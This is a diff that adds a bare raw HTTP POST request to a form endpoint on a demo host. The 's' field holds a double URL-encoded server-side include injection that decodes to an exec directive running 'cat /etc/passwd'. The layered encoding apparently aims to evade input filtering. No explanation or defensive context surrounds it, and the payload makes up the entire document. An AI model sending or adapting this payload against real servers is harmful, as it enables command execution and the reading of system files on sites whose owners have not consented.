@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 76
+Connection: close
+
+s=%253C%2521--%2523exec%2Bcmd%253D%2522cat%2B%252Fetc%252Fpasswd%2522--%253E
